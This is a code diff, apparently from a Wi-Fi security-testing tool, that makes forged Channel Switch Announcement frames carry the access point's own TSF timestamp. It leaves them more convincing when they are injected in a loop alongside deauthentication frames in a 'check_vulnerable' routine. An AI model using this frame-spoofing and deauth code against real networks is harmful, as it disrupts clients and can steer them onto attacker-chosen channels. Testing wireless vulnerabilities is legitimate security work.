@@ -101,8 +101,10 @@ vector<frame_raw_t> get_CSA_frames(const HWAddress<6> &ap_mac, const Channel &ap
 	if(add_deauth) frames.push_back(deauth_attack::make_deauth(ap_mac, sta_mac).serialize());
 	return frames;
 }
-void update_time_CSA_frames(vector<frame_raw_t> &frames) {
-	const uint64_t ts = duration_cast<microseconds>(steady_clock::now().time_since_epoch()).count();
+void update_time_CSA_frames(vector<frame_raw_t> &frames,
+	uint64_t ap_tsf_base, steady_clock::time_point capture_time) {
+	const uint64_t ts = ap_tsf_base + static_cast<uint64_t>(
+		duration_cast<microseconds>(steady_clock::now() - capture_time).count());
 	for(auto &raw : frames) {
 		const uint16_t rt_len = radiotap::get_rt_len(raw);
 		if(rt_len >= raw.size()) continue;
@@ -115,8 +117,9 @@ void update_time_CSA_frames(vector<frame_raw_t> &frames) {
 			raw[ts_off + i] = static_cast<uint8_t>(ts >> (8 * i));
 	}
 }
-static void send_CSA_frames(PacketSender &sender, vector<frame_raw_t> &frames) {
-	update_time_CSA_frames(frames);
+static void send_CSA_frames(PacketSender &sender, vector<frame_raw_t> &frames,
+	uint64_t ap_tsf_base, steady_clock::time_point capture_time) {
+	update_time_CSA_frames(frames, ap_tsf_base, capture_time);
 	for(const auto &raw : frames) {
 		RadioTap rt(raw.data(), raw.size());
 		sender.send(rt);
@@ -131,6 +134,8 @@ void check_vulnerable(const HWAddress<6> &ap_mac, const HWAddress<6> &sta_mac, c
 	const unique_ptr<Dot11Beacon> beacon =
 		scan::RSN_scan(iface_name, RSN_scan_timeout_sec, ap_mac, nullopt, netns);
 	if(!beacon) throw run_err("Not found beacon for reproduce");
+	const uint64_t ap_tsf0 = beacon->timestamp();
+	const auto scan_time = steady_clock::now();
 	log(LogLevel::INFO,
 		"check_vulnerable called with:\n"
 		"AP MAC: {}\n"
@@ -145,7 +150,7 @@ void check_vulnerable(const HWAddress<6> &ap_mac, const HWAddress<6> &sta_mac, c
 		ssid);
 	vector<frame_raw_t> frames = get_CSA_frames(ap_mac, ap_channel, new_channel, beacon, sta_mac, true);
 	while(steady_clock::now() < end_time) {
-		send_CSA_frames(sender, frames);
+		send_CSA_frames(sender, frames, ap_tsf0, scan_time);
 		interruptible_sleep(milliseconds(ms_interval));
 	}
 }
